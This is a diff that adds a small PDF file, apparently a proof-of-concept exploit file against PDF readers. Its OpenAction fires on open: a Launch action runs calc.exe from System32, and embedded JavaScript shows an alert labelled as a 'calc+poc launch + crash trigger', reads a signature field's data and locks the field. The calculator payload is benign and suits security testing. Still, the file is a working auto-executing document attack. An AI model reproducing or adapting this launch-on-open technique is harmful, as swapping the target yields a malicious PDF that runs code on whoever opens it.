@@ -1,0 +1,32 @@
+%PDF-1.3
+%¿÷¢þ
+1 0 obj
+<< /AcroForm << /DA (0 0 0 rg /Helv 12 Tf) /DR << /Font << /Helv << /BaseFont /Helvetica /Subtype /Type1 /Type /Font >> >> >> /Fields [ 2 0 R ] /NeedAppearances true /SigFlags 3 >> /OpenAction [ << /S /Launch /Win << /D (C:\\\\Windows\\\\System32) /F (C:\\\\Windows\\\\System32\\\\calc.exe) /O (open) >> >> << /JS (\napp.alert\('Chain: calc+poc launch + crash trigger'\);\nvar si = this.getField\('Signature_0'\).signatureInfo\(\);\nthis.getField\('Signature_0'\).setLock\(true\);\nJSON.stringify\(si\);\n) /S /JavaScript >> ] /Pages 3 0 R /Type /Catalog >>
+endobj
+2 0 obj
+<< /BS << /S /S /W 1 >> /DA (0 0 0 rg /Helv 12 Tf) /F 4 /FT /Sig /MK << /BC [ 0 0 0 ] /BG [ 1 1 1 ] >> /P 4 0 R /Rect [ 100 700 300 730 ] /Subtype /Widget /T (Signature_0) /Type /Annot >>
+endobj
+3 0 obj
+<< /Count 1 /Kids [ 4 0 R ] /Type /Pages >>
+endobj
+4 0 obj
+<< /Annots [ 2 0 R ] /Contents 5 0 R /MediaBox [ 0 0 612 792 ] /Parent 3 0 R /Resources << >> /Type /Page >>
+endobj
+5 0 obj
+<< /Length 0 /Filter /FlateDecode >>
+stream
+
+endstream
+endobj
+xref
+0 6
+0000000000 65535 f 
+0000000015 00000 n 
+0000000588 00000 n 
+0000000791 00000 n 
+0000000850 00000 n 
+0000000974 00000 n 
+trailer << /Root 1 0 R /Size 6 /ID [<38bad380b65fe7b531260603603cf2d5><38bad380b65fe7b531260603603cf2d5>] >>
+startxref
+1044
+%%EOF
